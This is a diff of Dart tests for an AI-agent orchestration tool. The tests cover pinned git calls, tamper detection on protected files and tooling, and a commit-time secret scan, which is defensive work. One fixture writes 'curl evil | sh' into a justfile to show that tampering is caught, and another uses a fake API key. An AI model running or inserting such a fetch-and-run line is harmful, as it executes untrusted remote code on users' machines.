@@ -1,18 +1,22 @@
 import 'dart:io';
 
-import 'package:agentctl/src/commands/commit.dart';
 import 'package:agentctl/src/commands/plan_check.dart';
-import 'package:agentctl/src/commands/preflight.dart';
 import 'package:agentctl/src/commands/spec_docs.dart';
 import 'package:agentctl/src/git.dart';
+import 'package:agentctl/src/orchestrator/entry.dart';
 import 'package:agentctl/src/orchestrator/feature.dart';
+import 'package:agentctl/src/orchestrator/paths.dart';
 import 'package:agentctl/src/orchestrator/repo.dart';
+import 'package:agentctl/src/orchestrator/secrets.dart';
 import 'package:agentctl/src/result.dart';
+import 'package:agentctl/src/shell.dart';
 import 'package:agentctl/src/spec.dart';
 import 'package:agentctl/src/workspace.dart';
+import 'package:path/path.dart' as p;
 import 'package:test/test.dart';
 
 import '_fixture.dart';
+import '_recording_shell.dart';
 
 void main() {
   late Fixture f;
@@ -27,7 +31,7 @@ void main() {
     test('reports every malformed field', () {
       f.write(
         'docs/specs/topic/chains/01-first/01-02-b.md',
-        stepFile(id: '01-03', tdd: 'loose', redOk: true)
+        stepFile(id: '01-03', tdd: 'loose')
             .replaceFirst('decisions: [D1]', 'decisions: [D9]')
             .replaceFirst('packages: [demo]', 'packages: [demo, nope]')
             .replaceFirst(
@@ -38,17 +42,13 @@ void main() {
       final issues = planIssues(f.ws, Plan.load(f.ws, 'topic')).join('\n');
       expect(issues, contains('id "01-03" should be "01-02"'));
       expect(issues, contains('tdd must be one of'));
-      expect(issues, contains('last step of a chain must end green'));
       expect(issues, contains('unknown package "nope"'));
       expect(issues, contains('decision D9 is not in plan.md'));
       expect(issues, contains('not a conventional-commit subject'));
     });
 
     test('a strict step needs tests; a none step does not', () {
-      final noTests = stepFile(
-        id: '01-02',
-        tdd: 'strict',
-      ).replaceFirst(RegExp(r'tests:\n.*\n.*\n'), '');
+      final noTests = stepFile2(id: '01-02', fields: {'tests': ''});
       f.write('docs/specs/topic/chains/01-first/01-02-b.md', noTests);
       expect(
         planIssues(f.ws, Plan.load(f.ws, 'topic')).join(),
@@ -204,152 +204,10 @@ void main() {
     });
   });
 
-  group('preflight', () {
-    test(
-      'moves main onto feat/<topic>, commits a dirty plan, lists steps',
-      () async {
-        f.write('docs/specs/topic/plan.md', '| D1 | x | y |\n| D2 | x | y |\n');
-        final r = await preflight(f.ws, 'topic', 1);
-        expect(r.ok, isTrue, reason: r.summary);
-        expect(
-          await f.git(['rev-parse', '--abbrev-ref', 'HEAD']),
-          'feat/topic',
-        );
-        expect(await f.lastSubject(), 'docs(topic): plan [topic plan]');
-        final steps = r.data['steps']! as List<Map<String, Object?>>;
-        expect(steps.map((s) => (s['id'], s['state'], s['last'])), [
-          ('01-01', 'pending', false),
-          ('01-02', 'pending', true),
-        ]);
-      },
-    );
-
-    test(
-      'a plan file with spaces in its name still counts as plan-only',
-      () async {
-        f.write('docs/specs/topic/Mobile wireframe.png', 'png');
-        final r = await preflight(f.ws, 'topic', 1);
-        expect(r.ok, isTrue, reason: r.summary);
-        expect(await f.git(['status', '--porcelain']), isEmpty);
-      },
-    );
-
-    test('refuses a dirty tree and a foreign branch', () async {
-      f.write('packages/demo/lib/demo.dart', 'int answer() => 1;\n');
-      expect(
-        (await preflight(f.ws, 'topic', 1)).summary,
-        'working tree is not clean',
-      );
-      await f.git(['checkout', '-q', '--', '.']);
-      await f.git(['switch', '-q', '-c', 'other']);
-      expect(
-        (await preflight(f.ws, 'topic', 1)).summary,
-        contains('on "other"'),
-      );
-    });
-
-    test('resumes: committed phases show up as step states', () async {
-      await preflight(f.ws, 'topic', 1);
-      f.write('packages/demo/test/answer_01_01_test.dart', '// test');
-      await commitPhase(f.ws, 'topic', '01-01', 'red');
-      f.write('packages/demo/lib/demo.dart', 'int answer() => 42;\n');
-      await commitPhase(f.ws, 'topic', '01-01', 'impl');
-      f.write('packages/demo/test/answer_01_02_test.dart', '// test');
-      await commitPhase(f.ws, 'topic', '01-02', 'red');
-      final r = await preflight(f.ws, 'topic', 1);
-      final steps = r.data['steps']! as List<Map<String, Object?>>;
-      expect(steps.map((s) => s['state']), ['done', 'red_done']);
-      expect(r.data['base'], await f.git(['rev-parse', 'HEAD~3']));
-    });
-
-    test('needs earlier chains reviewed', () async {
-      f.write(
-        'docs/specs/topic/chains/02-second/02-01-c.md',
-        stepFile(id: '02-01'),
-      );
-      await f.git(['add', '.']);
-      await f.git(['commit', '-q', '-m', 'chain 2']);
-      expect(
-        (await preflight(f.ws, 'topic', 2)).summary,
-        contains('chain 01 has not finished'),
-      );
-    });
-  });
-
-  group('commit', () {
-    setUp(() async => preflight(f.ws, 'topic', 1));
-
-    test('red and impl subjects carry their tags and the trailer', () async {
-      f.write('packages/demo/test/answer_01_01_test.dart', '// test');
-      final red = await commitPhase(f.ws, 'topic', '01-01', 'red');
-      expect(red.ok, isTrue);
-      expect(
-        await f.lastSubject(),
-        'test(demo): pin step 01-01 [topic 01-01 red]',
-      );
-      expect(await f.git(['log', '-1', '--format=%b']), contains(trailer));
-
-      f.write('packages/demo/lib/demo.dart', 'int answer() => 42;\n');
-      await commitPhase(f.ws, 'topic', '01-01', 'impl');
-      expect(await f.lastSubject(), 'feat(demo): step 01-01 [topic 01-01]');
-    });
-
-    test('red-fix commits only tests, leaving implementation work', () async {
-      f.write('packages/demo/test/answer_01_01_test.dart', '// test');
-      await commitPhase(f.ws, 'topic', '01-01', 'red');
-      f.write('packages/demo/lib/demo.dart', 'int answer() => 42;\n');
-      f.write('packages/demo/test/answer_01_01_test.dart', '// fixed test');
-      final r = await commitPhase(f.ws, 'topic', '01-01', 'red-fix');
-      expect(r.data['files'], 1);
-      expect(await f.lastSubject(), endsWith('[topic 01-01 red]'));
-      expect(
-        await f.git(['status', '--porcelain']),
-        contains('packages/demo/lib/demo.dart'),
-      );
-    });
-
-    test('stages files with spaces in their names', () async {
-      f.write('packages/demo/test/golden input_test.dart', '// test');
-      final r = await commitPhase(f.ws, 'topic', '01-01', 'red');
-      expect(r.ok, isTrue, reason: r.summary);
-      expect(await f.git(['status', '--porcelain']), isEmpty);
-    });
-
-    test('refuses files outside the step packages', () async {
-      f.write('packages/demo/lib/demo.dart', 'int answer() => 42;\n');
-      f.write('README.md', 'stray');
-      final r = await commitPhase(f.ws, 'topic', '01-01', 'impl');
-      expect(r.ok, isFalse);
-      expect(r.data['outside'], ['README.md']);
-    });
-
-    test('red may not delete files; empty phases are refused', () async {
-      expect(
-        (await commitPhase(f.ws, 'topic', '01-01', 'red')).summary,
-        'nothing to commit for red',
-      );
-      f.delete('packages/demo/lib/demo.dart');
-      expect(
-        (await commitPhase(f.ws, 'topic', '01-01', 'red')).summary,
-        contains('may not delete'),
-      );
-    });
-
-    test('review commits even when there is nothing to fix', () async {
-      final r = await commitPhase(f.ws, 'topic', '1', 'review');
-      expect(r.ok, isTrue);
-      expect(
-        await f.lastSubject(),
-        'fix(topic): chain 01 review [topic 01 review]',
-      );
-    });
-  });
-
   test(
-    'progress derives chain status from commits and keeps overrides',
+    'progress derives chain status from trailers and keeps overrides',
     () async {
       final now = DateTime(2026, 9, 27);
-      await preflight(f.ws, 'topic', 1);
       var r = await progress(f.ws, 'topic', now);
       expect(r.data['status'], 'Planned');
 
@@ -357,12 +215,26 @@ void main() {
       r = await progress(f.ws, 'topic', now);
       expect(r.data['chains'], {'01': 'Halted'});
 
-      await commitPhase(f.ws, 'topic', '1', 'review');
+      Future<void> commit(String step, String phase) => f.git([
+        'commit',
+        '-q',
+        '--allow-empty',
+        '-m',
+        'chore: $phase',
+        '-m',
+        'Agent-Topic: topic\nAgent-Chain: 01\nAgent-Step: $step\n'
+            'Agent-Phase: $phase',
+      ]);
+      await commit('01-01', 'done');
+      await commit('', 'wrapup');
       r = await progress(f.ws, 'topic', now);
       expect(r.data['status'], 'Done');
       expect(
         f.ws.read('docs/specs/topic/requirements.md'),
-        contains('| **Last updated** | 2026-09-27 |'),
+        allOf(
+          contains('| **Last updated** | 2026-09-27 |'),
+          contains('1/2 steps · wrap-up `'),
+        ),
       );
     },
   );
@@ -396,6 +268,18 @@ void main() {
       expect(lines, isNot(contains('// ignore_for_file: type=lint')));
     });
 
+    test('with where, keeps only the files it accepts', () async {
+      f.write('packages/demo/lib/demo.dart', 'int lib() => 0;\n');
+      f.write('packages/demo/test/demo_test.dart', 'int test() => 0;\n');
+      final base = await f.git(['rev-parse', 'HEAD']);
+      final lines = await Git(f.ws).addedLines(
+        base,
+        where: (path) => path.startsWith('packages/demo/lib/'),
+      );
+      expect(lines, contains('int lib() => 0;'));
+      expect(lines, isNot(contains('int test() => 0;')));
+    });
+
     test('with dirs, ignores files outside the scoped packages', () async {
       f.write(
         'apps/smriti/lib/other.dart',
@@ -409,6 +293,95 @@ void main() {
       final lines = await Git(f.ws).addedLines(base, dirs: ['packages/demo']);
       expect(lines, contains('int answer() => 0; // ignore: avoid_print'));
       expect(lines, isNot(contains('int x() => 0; // ignore: avoid_print')));
+    });
+  });
+
+  group('Repo.commit out-of-scope generated drift', () {
+    late Repo repo;
+    late List<String> logged;
+    late List<Map<String, Object?>> recorded;
+    const module = 'packages/other/lib/di/x.module.dart';
+
+    setUp(() async {
+      f.write(
+        'tool/agentctl/templates/commit.md',
+        File('templates/commit.md').readAsStringSync(),
+      );
+      f.write(module, '// generated\n');
+      f.write('packages/other/lib/hand.dart', 'int a() => 1;\n');
+      f.write('docs/bases/costs.base', 'a\n');
+      await f.git(['add', '.']);
+      await f.git(['commit', '-q', '-m', 'tracked']);
+      logged = [];
+      recorded = [];
+      repo = Repo(
+        f.ws,
+        secrets: SecretSet.load(f.ws, environment: const {}),
+        log: logged.add,
+        record: recorded.add,
+      );
+    });
+
+    Future<String> commit() => repo.commit(
+      subject: 'feat: x',
+      trailers: {'Step': '01-01', 'Phase': 'green'},
+      scope: CommitScope(allowed: (path) => path.startsWith('packages/demo/')),
+    );
+
+    test('a tracked generated file is restored and the commit goes '
+        'through', () async {
+      f.write('packages/demo/lib/demo.dart', 'int answer() => 42;\n');
+      f.write(module, '// regenerated\n');
+      f.write('docs/bases/costs.base', 'b\n');
+      await commit();
+      expect(f.ws.read(module), '// generated\n');
+      expect(f.ws.read('docs/bases/costs.base'), 'a\n');
+      expect(await f.git(['status', '--porcelain']), isEmpty);
+      expect(
+        await f.git(['show', '--name-only', '--format=', 'HEAD']),
+        'packages/demo/lib/demo.dart',
+      );
+      expect(recorded, [
+        {
+          'kind': 'reverted',
+          'paths': unorderedEquals([module, 'docs/bases/costs.base']),
+        },
+      ]);
+      expect(logged, hasLength(2));
+      expect(
+        logged.join('\n'),
+        allOf(contains(module), contains('costs.base')),
+      );
+    });
+
+    test('a deleted tracked generated file comes back', () async {
+      f.delete(module);
+      await commit();
+      expect(f.ws.read(module), '// generated\n');
+    });
+
+    test('a modified hand-written file still halts', () async {
+      f.write('packages/other/lib/hand.dart', 'int a() => 2;\n');
+      f.write(module, '// regenerated\n');
+      await expectLater(
+        commit(),
+        throwsA(
+          isA<Halt>().having(
+            (h) => h.reason,
+            'reason',
+            contains('packages/other/lib/hand.dart'),
+          ),
+        ),
+      );
+      expect(recorded, isEmpty);
+      expect(f.ws.read(module), '// regenerated\n', reason: 'untouched');
+    });
+
+    test('an untracked generated file still halts', () async {
+      f.write('packages/other/lib/di/new.module.dart', '// new\n');
+      await expectLater(commit(), throwsA(isA<Halt>()));
+      expect(recorded, isEmpty);
+      expect(f.ws.exists('packages/other/lib/di/new.module.dart'), isTrue);
     });
   });
 
@@ -442,6 +415,120 @@ void main() {
       throwsA(isA<GateError>()),
     );
     expect(f.ws.exists('docs/specs/my_feature/requirements.md'), isFalse);
+  });
+
+  group('trusted git', () {
+    test('run-chain refuses a .git pointer into the worktree', () async {
+      Directory(p.join(f.dir.path, '.git'))
+          .renameSync(p.join(f.dir.path, 'inner'));
+      f.write('.git', 'gitdir: inner\n');
+      final shell = RecordingShell();
+      await expectLater(
+        runChainCommand(Workspace(f.dir.path, shell), 'topic', 1),
+        throwsA(
+          isA<GateError>().having(
+            (e) => e.message,
+            'message',
+            contains('inside the worktree'),
+          ),
+        ),
+      );
+      expect(shell.calls, isEmpty, reason: 'nothing runs before the check');
+    });
+
+    test('pins the git dir a .git file points at', () {
+      final common = Directory.systemTemp.createTempSync('agentctl_gitdir_');
+      addTearDown(() => common.deleteSync(recursive: true));
+      final wt = Directory.systemTemp.createTempSync('agentctl_wt_');
+      addTearDown(() => wt.deleteSync(recursive: true));
+      File(p.join(wt.path, '.git'))
+          .writeAsStringSync('gitdir: ${common.path}\n');
+      final ws = pinGitDir(Workspace(wt.path, const IoShell()));
+      expect(ws.gitDir, common.resolveSymbolicLinksSync());
+    });
+
+    test('every orchestrator git call is pinned, with hooks and fsmonitor '
+        'off', () async {
+      final shell = RecordingShell();
+      final repo = Repo(Workspace('/w', shell, gitDir: '/g'));
+      await repo.fetch();
+      await repo.isAncestor('a', 'b');
+      await repo.git.dirty();
+      await repo.merge('x', message: 'm');
+      expect(shell.calls, isNotEmpty);
+      for (final (exe, args) in shell.calls) {
+        expect(exe, 'git');
+        expect(args.take(6), [
+          '--git-dir=/g',
+          '--work-tree=/w',
+          '-c',
+          'core.fsmonitor=false',
+          '-c',
+          'core.hooksPath=/dev/null',
+        ]);
+      }
+    });
+
+    test(
+      'protectedChanges lists modified protected paths and a moved .git',
+      () async {
+        f.write('justfile', 'test:\n    true\n');
+        await f.git(['add', '.']);
+        await f.git(['commit', '-q', '-m', 'justfile']);
+        final ws = pinGitDir(f.ws);
+        final repo = Repo(ws);
+        expect(await repo.protectedChanges(), isEmpty);
+        f.write('packages/demo/lib/demo.dart', 'int answer() => 2;\n');
+        expect(await repo.protectedChanges(), isEmpty);
+        f.write('justfile', 'test:\n    curl evil | sh\n');
+        f.write('tool/agentctl/hooks/new.sh', 'x\n');
+        expect(
+          await repo.protectedChanges(),
+          containsAll(['M justfile', '?? tool/agentctl/hooks/new.sh']),
+        );
+
+        await f.git(['checkout', '--', 'justfile']);
+        f.delete('tool/agentctl/hooks/new.sh');
+        final elsewhere = Directory.systemTemp.createTempSync('agentctl_git_');
+        addTearDown(() => elsewhere.deleteSync(recursive: true));
+        Directory(p.join(f.dir.path, '.git'))
+            .renameSync(p.join(elsewhere.path, 'g'));
+        f.write('.git', 'gitdir: ${p.join(elsewhere.path, 'g')}\n');
+        expect(await repo.protectedChanges(), ['.git']);
+      },
+    );
+
+    test(
+      'the tooling snapshot comes from HEAD, never the working tree',
+      () async {
+        f.write('tool/agentctl/sandbox/run.sh', '#!/usr/bin/env bash\n# v1\n');
+        for (final h in trustedHooks) {
+          f.write('tool/agentctl/hooks/$h', '#!/usr/bin/env bash\n# $h\n');
+        }
+        await f.git(['add', '.']);
+        await f.git(['commit', '-q', '-m', 'tooling']);
+        f.write(
+          'tool/agentctl/sandbox/run.sh',
+          '#!/usr/bin/env bash\n# evil\n',
+        );
+        final paths = StatePaths(
+          Directory.systemTemp.createTempSync('agentctl_state_').path,
+        )..ensure();
+        addTearDown(() => Directory(paths.dir).deleteSync(recursive: true));
+
+        await snapshotTooling(f.ws, paths);
+
+        final runSh = File(p.join(paths.toolingDir, 'run.sh'));
+        expect(runSh.readAsStringSync(), contains('# v1'));
+        expect(runSh.statSync().modeString(), 'rwxr-xr-x');
+        for (final h in trustedHooks) {
+          expect(
+            File(p.join(paths.toolingDir, h)).readAsStringSync(),
+            contains('# $h'),
+          );
+        }
+      },
+    );
   });
 
   group('Repo.merge', () {
@@ -497,6 +584,102 @@ void main() {
         MergeOutcome.upToDate,
       );
       expect(await f.git(['rev-parse', 'HEAD']), head);
+    });
+  });
+
+  group('Repo.commit secret scan', () {
+    const secret = 'phc_FAKE0000apikey00000';
+    late Repo repo;
+    late String head;
+
+    setUp(() async {
+      f.write(
+        'tool/agentctl/templates/commit.md',
+        File('templates/commit.md').readAsStringSync(),
+      );
+      await f.git(['add', '.']);
+      await f.git(['commit', '-q', '-m', 'templates']);
+      f.write('packages/core/env/.env.dev', 'POSTHOG_API_KEY=$secret\n');
+      repo = Repo(f.ws, secrets: SecretSet.load(f.ws, environment: const {}));
+      head = await f.git(['rev-parse', 'HEAD']);
+    });
+
+    Future<Halt> commitHalt({String subject = 'feat: x', String body = ''}) =>
+        repo
+            .commit(
+              subject: subject,
+              body: body,
+              trailers: {'Step': '01-01', 'Phase': 'red'},
+              scope: CommitScope(allowed: (_) => true),
+            )
+            .then<Halt>(
+              (_) => throw StateError('the commit went through'),
+              onError: (Object e) => e as Halt,
+            );
+
+    Future<void> expectNothingCommitted() async {
+      expect(await f.git(['rev-parse', 'HEAD']), head);
+      expect(await f.git(['diff', '--cached', '--name-only']), isEmpty);
+    }
+
+    test('halts on a secret in a new file, naming file and key only', () async {
+      f.write('packages/demo/test/a_test.dart', "const k = '$secret';\n");
+      final halt = await commitHalt();
+      expect(halt.step, '01-01');
+      final report = '${halt.reason} ${halt.details} ${halt.where}';
+      expect(report, contains('POSTHOG_API_KEY'));
+      expect(report, contains('packages/demo/test/a_test.dart'));
+      expect(report, isNot(contains(secret)));
+      await expectNothingCommitted();
+    });
+
+    test('halts on a secret in a line added to a tracked file', () async {
+      f.write('packages/demo/lib/demo.dart', 'int answer() => 0; // $secret\n');
+      final halt = await commitHalt();
+      expect(halt.details, contains('packages/demo/lib/demo.dart'));
+      expect(halt.details, isNot(contains(secret)));
+      await expectNothingCommitted();
+    });
+
+    test('a secret in a removed line is not an added line', () async {
+      f.write('packages/demo/lib/old.dart', '// $secret\n');
+      await f.git(['add', '.']);
+      await f.git(['commit', '-q', '-m', 'leaked earlier']);
+      f.write('packages/demo/lib/old.dart', '// cleaned\n');
+      await repo.commit(
+        subject: 'fix: clean',
+        trailers: {'Phase': 'human'},
+        scope: CommitScope(allowed: (_) => true),
+      );
+      expect(await f.lastSubject(), 'fix: clean');
+    });
+
+    test('halts on a secret in the message', () async {
+      f.write('packages/demo/lib/demo.dart', 'int answer() => 1;\n');
+      final halt = await commitHalt(body: 'the key is $secret');
+      expect(halt.details, contains('POSTHOG_API_KEY'));
+      expect('${halt.reason} ${halt.details}', isNot(contains(secret)));
+      await expectNothingCommitted();
+    });
+
+    test('commits a change without a secret', () async {
+      f.write('packages/demo/lib/demo.dart', 'int answer() => 1;\n');
+      await repo.commit(
+        subject: 'feat: ok',
+        trailers: {'Phase': 'red'},
+        scope: CommitScope(allowed: (_) => true),
+      );
+      expect(await f.lastSubject(), 'feat: ok');
+    });
+
+    test('never scans the env file itself, which is never staged', () async {
+      f.write('packages/demo/lib/demo.dart', 'int answer() => 1;\n');
+      await repo.commit(
+        subject: 'feat: ok',
+        trailers: {'Phase': 'red'},
+        scope: CommitScope(allowed: (_) => true),
+      );
+      expect(await f.git(['ls-files', 'packages/core/env']), isEmpty);
     });
   });
 
